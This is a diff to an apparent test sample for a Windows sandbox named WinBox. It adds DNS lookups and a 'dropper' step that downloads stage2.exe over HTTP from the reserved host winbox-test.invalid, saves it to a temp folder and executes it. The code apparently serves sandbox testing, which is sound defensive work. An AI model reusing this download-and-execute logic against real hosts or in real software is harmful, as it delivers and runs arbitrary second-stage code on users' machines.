@@ -6,7 +6,13 @@
 #include <stdio.h>
 #include <string.h>
 
+#include <windns.h>
+#include <winhttp.h>
+#include <vector>
+
 #pragma comment(lib, "ws2_32.lib")
+#pragma comment(lib, "dnsapi.lib")
+#pragma comment(lib, "winhttp.lib")
 
 static void Step(const char* s) { printf("[sample] %s\n", s); }
 
@@ -96,7 +102,61 @@ int main()
         rc = sendto(u, query, sizeof(query), 0, (sockaddr*)&out, sizeof(out));
         printf("[sample]   sendto  -> %d (WSA error %d)\n", rc, rc < 0 ? WSAGetLastError() : 0);
         closesocket(u);
+
+        // ".invalid" is reserved (RFC 2606) and never resolves.
+        Step("dns: getaddrinfo + DnsQuery_W for winbox-test.invalid (try --dns sinkhole / block)");
+        addrinfo* res = nullptr;
+        rc = getaddrinfo("winbox-test.invalid", "80", nullptr, &res);
+        printf("[sample]   getaddrinfo -> %d%s\n", rc, rc == 0 ? " (resolved)" : "");
+        if (res)
+            freeaddrinfo(res);
+        PDNS_RECORD rec = nullptr;
+        DNS_STATUS ds = DnsQuery_W(L"winbox-test.invalid", DNS_TYPE_A, DNS_QUERY_STANDARD, nullptr, &rec, nullptr);
+        printf("[sample]   DnsQuery_W  -> %ld\n", (long)ds);
+        if (rec)
+            DnsRecordListFree(rec, DnsFreeRecordList);
         WSACleanup();
+    }
+
+    // Dropper behaviour: download a second stage over HTTP, save it, run it. Under WinBox the
+    // download is answered by the fake internet with a harmless stand-in executable.
+    Step("dropper: WinHTTP GET http://winbox-test.invalid/stage2.exe, save to TEMP, run it");
+    HINTERNET hs = WinHttpOpen(L"WinBoxSample/1.0", WINHTTP_ACCESS_TYPE_NO_PROXY, nullptr, nullptr, 0);
+    HINTERNET hc = hs ? WinHttpConnect(hs, L"winbox-test.invalid", 80, 0) : nullptr;
+    HINTERNET hr = hc ? WinHttpOpenRequest(hc, L"GET", L"/stage2.exe", nullptr, nullptr, nullptr, 0) : nullptr;
+    std::vector<char> body;
+    if (hr && WinHttpSendRequest(hr, nullptr, 0, nullptr, 0, 0, 0) && WinHttpReceiveResponse(hr, nullptr)) {
+        char chunk[8192];
+        DWORD got = 0;
+        while (WinHttpReadData(hr, chunk, sizeof(chunk), &got) && got)
+            body.insert(body.end(), chunk, chunk + got);
+    }
+    printf("[sample]   downloaded %zu bytes (error %lu)\n", body.size(), body.empty() ? GetLastError() : 0);
+    if (hr) WinHttpCloseHandle(hr);
+    if (hc) WinHttpCloseHandle(hc);
+    if (hs) WinHttpCloseHandle(hs);
+    if (body.size() > 2 && body[0] == 'M' && body[1] == 'Z') {
+        wchar_t stage2[MAX_PATH];
+        swprintf_s(stage2, L"%lsstage2.exe", dir);
+        HANDLE out = CreateFileW(stage2, GENERIC_WRITE, 0, nullptr, CREATE_ALWAYS, 0, nullptr);
+        if (out != INVALID_HANDLE_VALUE) {
+            DWORD w;
+            WriteFile(out, body.data(), (DWORD)body.size(), &w, nullptr);
+            CloseHandle(out);
+            STARTUPINFOW s2{sizeof(s2)};
+            PROCESS_INFORMATION p2{};
+            if (CreateProcessW(stage2, nullptr, nullptr, nullptr, FALSE, 0, nullptr, nullptr, &s2, &p2)) {
+                WaitForSingleObject(p2.hProcess, 10000);
+                DWORD code = 0;
+                GetExitCodeProcess(p2.hProcess, &code);
+                printf("[sample]   stage 2 ran, exit code %lu\n", code);
+                CloseHandle(p2.hThread);
+                CloseHandle(p2.hProcess);
+            } else {
+                printf("[sample]   could not start stage 2 (error %lu)\n", GetLastError());
+            }
+            DeleteFileW(stage2);
+        }
     }
 
     Step("process: spawn a child (cmd /c echo) and open it");
